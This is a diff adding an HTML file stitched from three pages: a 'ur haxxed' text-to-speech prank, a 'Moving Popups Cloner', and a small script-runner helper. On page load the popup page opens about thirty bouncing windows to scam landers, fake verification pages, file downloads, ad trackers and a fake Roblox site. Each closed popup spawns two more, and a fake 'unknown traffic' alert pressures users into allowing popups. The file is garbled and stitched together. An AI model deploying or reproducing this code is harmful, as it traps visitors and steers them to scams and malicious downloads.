@@ -1,0 +1,190 @@
+<!-- Language: HTML -->
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title></title>
+</head>
+<body>
+    <h1> </h1>
+    <p> </p>
+    <button id="speakButton">?</button>
+
+    <script>
+        // Function to trigger text-to-speech
+        function speakMessage(message) {
+            // Check if the browser supports speech synthesis
+            if ('speechSynthesis' in window) {
+                const utterance = new SpeechSynthesisUtterance(message);
+                
+                // Optional: Set properties like voice, pitch, rate, and volume
+                utterance.pitch = 1;  // default 1
+                utterance.rate = 1;   // default 1
+                utterance.volume = 1; // default 1
+
+                // Speak the text
+                window.speechSynthesis.speak(utterance);
+            } else {
+                alert("Sorry, your browser does not support text-to-speech.");
+            }
+        }
+
+        // Attach button event listener
+        document.getElementById("speakButton").addEventListener("click", () => {
+            speakMessage("ur haxxed by camomilegentle version 1.0");
+        });
+
+        // Optional: automatically play on page load
+        // speakMessage("ur haxxed by camomilegentle version 1.0");
+    </script>
+</body>
+</html>
+<!-- language: HTML -->
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Moving Popups Cloner</title>
+    <script>
+        // Function to open a popup and make it move around the screen
+        function openMovingPopup(url, width = 400, height = 300) {
+            let left = Math.random() * (screen.width - width);
+            let top = Math.random() * (screen.height - height);
+            let popup = window.open(url, '_blank', `width=${width},height=${height},left=${left},top=${top}`);
+
+            if (!popup) {
+                alert('we noticed unkown traffic on your browser. please allow popups in your browser to stop the traffic.');
+                return;
+            }
+
+            // Move the popup around
+            let dx = 2; // horizontal speed
+            let dy = 2; // vertical speed
+
+            let moveInterval = setInterval(() => {
+                if (popup.closed) {
+                    clearInterval(moveInterval);
+                    // Clone itself two times when closed
+                    for (let i = 0; i < 2; i++) {
+                        openMovingPopup(url, width, height);
+                    }
+                    return;
+                }
+                // Calculate new position
+                left += dx;
+                top += dy;
+
+                // Bounce from screen edges
+                if (left <= 0 || left + width >= screen.width) dx = -dx;
+                if (top <= 0 || top + height >= screen.height) dy = -dy;
+
+                try { popup.moveTo(left, top); } catch (e) {}
+            }, 20);
+        }
+
+        // Launch the first popup on page load
+        window.onload = () => {
+            openMovingPopup("https://droplora.com/click?key=23287d57b54ec2e3d2b5&sub1=483250718150928473&sub2=1126656&sub3=");
+openMovingPopup("https://camomilegentlemennotable.com/fjjuampu?key=bb51820cea4b3b9fa4594bbd9bd1f363")
+openMovingPopup("https://media.megafilehub1.xyz/file.zip?c=AAWAfml0dwUAn4ICAEJSFwASAAAAAAAE&s=358260")
+openMovingPopup("https://loaditfile.com/f66d6bcc437deed3a819dfb4fc6e7a5843d66f6d3cd4a40a")
+openMovingPopup("https://cardboxyou.com/auto-shutdown-genius/")
+openMovingPopup("https://airoptatanguer.co.in/click.php?key=d4a6hel92fb005ge5j2g&cost=0.00046464&click_id=4F0C6B40-FF0B-11F0-9FB4-AD964CD2A953&cid=1131989&zoneid=404575")
+openMovingPopup("https://lksda.com/prelanders/player2-pht-adr-d/index.html?fa=1&var_1=23083-9862-0-320574-38466-1769899025&var_2=358260&var_3=1_BR_337375&c_click_id=23083-9862-0-320574-38466-1769899025")
+openMovingPopup("https://to.trakzon.com/974MLX6/KM3XFLX/?source_id=VL_bfd233ff-f5d1-4013-8da7-dd3d97f7a3de&sub1=82ed6444-4fe5-447c-825a-c1e97dda8304&sub2=wvtficvqi51qdl0gjcm9o0a8&sub3=176995231010000TBRTV431414643214V402c2")
+openMovingPopup("https://octotraf.xyz/landers/download/1/2.php?lp_key=1769935a8a881237bb10954943b1e5e29629453680&domain=https://octotraf.xyz/click?lp=1")
+openMovingPopup("https://oundhertobeconsist.org/QkVMa3Z9Jj9WFAQEfz0jFCEWDE8rIX0fGAB3DlguBQAPMS5yYy0JAn91ahkTJnh9TQUveH1dUCl4ah1Lc2t%2FX1hxc2JcUDExP1ZGZDU%2BBUtyYykGFH91ah8fJnh9WkR0c3ldUDA9NVZHc3B%2BNEFwdWoCGCF4fV9QN3h%2BW0F2cHVSQ3twellPcXR1TRclIC9WR3VzfV5GdXd8WFAkNnFaUDAgKlYeNjE8GFNxBGlZMGd3CgoSMWsgHhcwKCMZWCwgOE5EBCIpHykpIDVORQQjIxlTcQENHRMxMSUTKQ4sIgAAJzc4AgUnaD8FMAgqOxguFQkfPFAtNj5WFyY2YgcDIzchBARsKykfUCg2OFZGZCAiGUtyYyAIAyN4IQQMKykgClNwA3lFRmd3fEMBKysoBAExYH5bGDZgfltHcmt8TkUAYH5bASsrel9TcQdpWUY6c3hCU3B1LRsGLiA7DhQpLDhORARwf1xYcXNpWUZqLiQfGy5gfihTcHUgAh0nYH5bEScmJwRfZ3d8CB4wKiEOU3ADfV9CbHViW1hyYH5bBSMjLRkfZ3cKXkV1a39dU3B1KQ8RZ3cKWkJ2a3xFRmx1ah8MJnhhWFA3KSMISzIxYSkkZ3cPGwJkLCpWRmQmOFZFZCY4CEt7YxMCPBcccVpBdHx1XkJzdH1aQHFjOR8Ec3h8W0xydXZbRGQwOBlEf3F4TQM2N39WRmQwOBlCf3VqHgIwcHFbUDcxPl1LcmM5HwR1eHxNACMpJQ9Lcw%3D%3D")
+openMovingPopup("https://7k.bet.br/?src=tammqczkgihsalwgittkstnef&utm_source=390228&utm_source=Prop&cid=1041826651450906549")
+openMovingPopup("file:///C:/Users/benja/OneDrive/%C3%81rea%20de%20Trabalho/DOWNLOADLINKS%20(1).html")
+openMovingPopup("https://roblox.vercel.app/")
+openMovingPopup("https://gift.dlp005.shop/lp/sw/public/global/humanVerify/?sclick_id=1042323137938863055&click_id=4e94f7sqqhovrc26&campaign_id=66&zone_id=10043772&geo=BR&city=Niter%C3%B3i&source=2&domain=de.lmaintrkbm.store&trktype=2&underswitch=N&backswitch=Y&tsback_type=tsback2&lp_key=17ba708107c8303524&st=rtf17f0545ccd408d71fa7b13030e8ad4ayu&coll_type=99&uclick=7sqqhovr&uclickhash=7sqqhovr-7sqqhovr-hq-0-hq-bzdz-bzbl-51be82&buurl=de.abacktrkbm.click&bmkey=wrsk04hqi8dc4ml3cbgr&of=bad39f#")
+openMovingPopup("https://dateyou2024.com/fdl/index-pt.htm?zoneid=10043772&banner=25208974&subzone_id=&os=windows&osv=win10&conn=broadband")
+openMovingPopup("https://controlgridworks.com/lander-004/?clickid=d60jb78hubcc738ibs3g&domain=www.smarthomelover.com")
+openMovingPopup("https://www.runoperagx.com/8JPSBFT/KM15N5P/?sub1=10043772&sub2=698136739ab08b0001a00077")
+openMovingPopup("https://droplora.com/click?key=23287d57b54ec2e3d2b5&sub1=483250718150928473&sub2=1126656&sub3=")
+openMovingPopup("https://droplora.com") 
+openMovingPopup("https://www.runoperagx.com") 
+openMovingPopup("oundhertobeconsist.org") 
+openMovingPopup("https://cybercriminator.github.io/idiot/") 
+openMovingPopup("http://staggeringbeauty.io/") 
+openMovingPopup("http://staggeringbeauty.io/") 
+openMovingPopup("http://staggeringbeauty.io/") 
+openMovingPopup("http://staggeringbeauty.io/") 
+openMovingPopup("https://jup.ag/tokens/7h7FjNZGZ54KJzUtvx2eS9u61HbPX8XZS8WjyQtrpump") 
+openMovingPopup("https://sourshaped.com/api/users?token=L2YwMjFhZTQ0P2tleT0xMGFmYWVjMzU0MDRmZmQ1ZWRiYWQwMTMxYmIzOGVlNiZzdWJtZXRyaWM9Mjg0OTkwMTk") 
+openMovingPopup("https://notice-57321.web-shield.co.in/push/sky/rbt-2/br.php?esif=79846450&clickid=wios9qee50of6k7gjer0hre2&pfeedname=main1&country=BR&model=Desktop&city=Rio+De+Janeiro&brand=Desktop&osversion=Windows+10&td=trk.verify-session.com&dom=web-shield.co.in&file=br&page=rbt-2&cep=SjtvZXa6oct6csaan7ZINdV1Na_HFjYFNprlu3syvyrnO2ewQy8bqp-CIJmlblj65nNEGjlJzH-AWHEyTE_QbBBCos1IE8t6pxuq3VAr1Ccyf4dCiR83w6xkXRLkhsGCgw86DH1ZNqFxyZxlCLjQq5VBRpfazpH69FptRvK3M4kTNCik5zOMmbUVgwpb-3_GK24e-6JUA94iTkBtCiTh7YeNcy6sLJGyim53uPCMAU5CzrlnXG5WDmCmMbBJqCFNeDZoVhjZVwoCCp8fAtDPD_8EXA1SvEgqpQNvwMqeL_X0orkeB6cO6dzBVoQuMZJh4e7_VrSgvyPfYr_xFPH7B34CIeMhnrrFK5X5T2hEWGHPvjLvXTGFtz1CdPH0FxqD1YtWxn6xhg4AY9iZaCtzM_X2WZU6uw8MREm-11eBTzLxQ2LyXWyvzWrF6K5hN_86niIBmm7w9nJWiY8CxbQVCzpPctNG3wcb7y3o0tGqj30oCDqYAHhQlgRmnqn6qHVnIu851mY8sOjMNSNaXuocpw&lptoken=173e70ee751176f39252&source=194731&campaign_id=520475&creative_id=0&geo=BR&cost=0.0009057734516655&click_id=69CB9AC0-06C0-11F1-BADE-51F56521A907&t1=source01&t2=520475&t3=194731&t4=mainstream") 
+alert("TAKE THE L");
+       };
+    </script>
+</head>
+<body>
+    <h1>primo permitir</h1>
+    <p>Check your browser for popups. Allow popups if blocked.</p>
+</body>
+</html
+<script>
+// Define the EXECUTEJAVA function
+function EXECUTEJAVA(scriptCode) {
+    try {
+        // Use Function constructor for safer execution than eval
+        new Function(scriptCode)();
+    } catch (err) {
+        console.error("Error executing script:", err);
+    }
+}
+
+// Example script to create moving popup on click
+const movingPopupScript = `
+document.addEventListener('click', function() {
+    // Remove existing popup if any
+    const oldPopup = document.getElementById('moving-popup');
+    if (oldPopup) oldPopup.remove();
+
+    // Create popup element
+    const popup = document.createElement('div');
+    popup.id = 'moving-popup';
+    popup.textContent = window.location.href; // Show site link
+    popup.style.position = 'fixed';
+    popup.style.top = '50px';
+    popup.style.left = '50px';
+    popup.style.padding = '10px 15px';
+    popup.style.background = 'rgba(0, 0, 0, 0.8)';
+    popup.style.color = '#fff';
+    popup.style.borderRadius = '6px';
+    popup.style.fontFamily = 'Arial, sans-serif';
+    popup.style.zIndex = '9999';
+    document.body.appendChild(popup);
+
+    // Movement variables
+    let posX = 50, posY = 50;
+    let dirX = 2, dirY = 2;
+    const speed = 10; // ms per frame
+
+    // Animate popup
+    const moveInterval = setInterval(() => {
+        const maxX = window.innerWidth - popup.offsetWidth;
+        const maxY = window.innerHeight - popup.offsetHeight;
+
+        posX += dirX;
+        posY += dirY;
+
+        // Bounce off edges
+        if (posX <= 0 || posX >= maxX) dirX *= -1;
+        if (posY <= 0 || posY >= maxY) dirY *= -1;
+
+        popup.style.left = posX + 'px';
+        popup.style.top = posY + 'px';
+    }, speed);
+
+    // Auto-remove after 5 seconds
+    setTimeout(() => {
+        clearInterval(moveInterval);
+        popup.remove();
+    }, 5000);
+});
+`;
+
+// Load the script
+EXECUTEJAVA(movingPopupScript);
+</script>
